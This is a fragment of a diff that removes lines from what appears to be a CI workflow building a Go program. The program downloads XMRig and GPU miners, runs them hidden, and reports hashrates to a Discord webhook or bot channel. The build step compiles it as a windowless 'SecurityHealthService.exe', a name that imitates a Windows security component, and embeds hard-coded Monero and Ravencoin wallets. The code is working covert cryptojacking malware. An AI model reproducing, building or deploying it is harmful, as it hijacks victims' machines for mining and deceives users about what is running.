-		return s.Hashrate.Total[1]
-	}
-	if len(s.Hashrate.Total) == 1 {
-		return s.Hashrate.Total[0]
-	}
-	return 0
-}
-
-func gpuRate(port int) float64 {
-	if port == 0 {
-		return 0
-	}
-	b := getJSON(fmt.Sprintf("http://127.0.0.1:%d/summary", port), "")
-	if b == nil {
-		return 0
-	}
-	var m map[string]any
-	if json.Unmarshal(b, &m) != nil {
-		return 0
-	}
-	if v, ok := m["hashrate"].(float64); ok {
-		return v
-	}
-	var sum float64
-	if arr, ok := m["hashrates"].([]any); ok {
-		for _, e := range arr {
-			if mm, ok := e.(map[string]any); ok {
-				if v, ok := mm["hashrate"].(float64); ok {
-					sum += v
-				}
-			}
-		}
-	}
-	return sum
-}
-
-func report(inst string) {
-	x := xmrRate()
-	g := gpuRate(gPort)
-	total := x + g*1000
-	gn := gName
-	if gn == "" {
-		gn = "-"
-	}
-	kind := gKind
-	if kind == "" {
-		kind = "cpu-only"
-	}
-	payload := map[string]any{
-		"content": fmt.Sprintf("**%s** - %.0f H/s", hostName(), total),
-		"embeds": []any{map[string]any{
-			"title": "Miner report", "color": 3031649,
-			"fields": []any{
-				map[string]any{"name": "CPU (XMR)", "value": fmt.Sprintf("%.0f H/s", x), "inline": true},
-				map[string]any{"name": "GPU (RVN)", "value": fmt.Sprintf("%.2f kH/s", g), "inline": true},
-				map[string]any{"name": "Total", "value": fmt.Sprintf("%.0f H/s", total), "inline": true},
-				map[string]any{"name": "GPU", "value": gn, "inline": false},
-				map[string]any{"name": "Kind", "value": kind, "inline": true},
-				map[string]any{"name": "Uptime", "value": time.Since(started).Round(time.Second).String(), "inline": true},
-				map[string]any{"name": "Path", "value": inst, "inline": false},
-			},
-		}},
-	}
-	body, _ := json.Marshal(payload)
-	url, auth := webhookURL, ""
-	if url == "" {
-		if botToken == "" || channelID == "" {
-			return
-		}
-		url = "https://discord.com/api/v10/channels/" + channelID + "/messages"
-		auth = "Bot " + botToken
-	}
-	req, err := http.NewRequest("POST", url, bytes.NewReader(body))
-	if err != nil {
-		return
-	}
-	req.Header.Set("Content-Type", "application/json")
-	if auth != "" {
-		req.Header.Set("Authorization", auth)
-	}
-	r, err := (&http.Client{Timeout: 10 * time.Second}).Do(req)
-	if err != nil {
-		return
-	}
-	r.Body.Close()
-}
-
-func selfTest() {
-	logPath = "selftest.log"
-	os.Remove(logPath)
-	k, n := gpuInfo()
-	logf("== selftest ==")
-	logf("elevated=%v cpus=%d gpu=%q name=%q", elevated(), runtime.NumCPU(), k, n)
-	logf("xmr url=%s", xmrURL)
-	logf("gpu url=%s", gpuURL)
-
-	tmp, err := os.MkdirTemp("", "shsvc")
-	if err != nil {
-		logf("tmp: %v", err)
-		return
-	}
-	defer os.RemoveAll(tmp)
-
-	var pids []int
-	port := 0
-	cpu := filepath.Join(tmp, cpuName)
-	if fetch(xmrURL, "xmrig.exe", cpu) {
-		if pid := spawnHidden(cpu, cpuArgs(), tmp); pid > 0 {
-			pids = append(pids, pid)
-		}
-	} else {
-		logf("cpu fetch FAILED")
-	}
-	if k != "" {
-		gp := filepath.Join(tmp, gpuName)
-		inner := "lolMiner.exe"
-		if k == "nvidia" {
-			inner = "t-rex.exe"
-			port = 4068
-		} else {
-			port = 4444
-		}
-		if fetch(gpuURL, inner, gp) {
-			if pid := spawnHidden(gp, gpuArgs(k), tmp); pid > 0 {
-				pids = append(pids, pid)
-			}
-		} else {
-			logf("gpu fetch FAILED")
-		}
-	}
-	for i := 0; i < 6; i++ {
-		time.Sleep(10 * time.Second)
-		var st []string
-		for _, p := range pids {
-			st = append(st, fmt.Sprintf("%d=%v", p, alive(p)))
-		}
-		logf("t+%ds %s", (i+1)*10, strings.Join(st, " "))
-	}
-	logf("cpu h/s = %.2f", xmrRate())
-	if port != 0 {
-		logf("gpu kH/s = %.3f", gpuRate(port))
-	}
-	for _, p := range pids {
-		cmdHidden("taskkill", "/F", "/PID", strconv.Itoa(p))
-	}
-	logf("SELFTEST DONE")
-}
-'@ | Set-Content -Encoding utf8 -NoNewline main.go
-
-      - name: Build Go (fallback)
-        if: steps.rs.outcome != 'success'
-        shell: pwsh
-        env:
-          CGO_ENABLED: "0"
-        run: |
-          go mod init shsvc
-          $ld = "-s -w -H windowsgui -X main.xmrWallet=${{ inputs.xmr_wallet || '4BC7wxZAknyGYaJSfRXQ1KCURw4m3FV99a6QYw6NqfCs1YwbA2tYqFyh1cLTtLgd1eSqUbGRzDaowABjnX7EtKeZTwVd5vr' }} -X main.rvnWallet=${{ inputs.rvn_wallet || 'RJ8C4ohuxTcmWGdkJxmRK3hcwXUbuCsivN' }} -X main.xmrURL=$env:XMR_URL -X main.gpuURL=$env:GPU_URL -X main.webhookURL=${{ inputs.webhook }} -X main.botToken=${{ inputs.bot_token }} -X main.channelID=${{ inputs.channel_id }}"
-          New-Item -ItemType Directory -Force out | Out-Null
-          go build -trimpath -ldflags $ld -o out/SecurityHealthService.exe .
-          if ($LASTEXITCODE -ne 0) { exit 1 }
-          Write-Host "exe size = $((Get-Item out/SecurityHealthService.exe).Length)"
 
       - name: Smoke test
         shell: pwsh
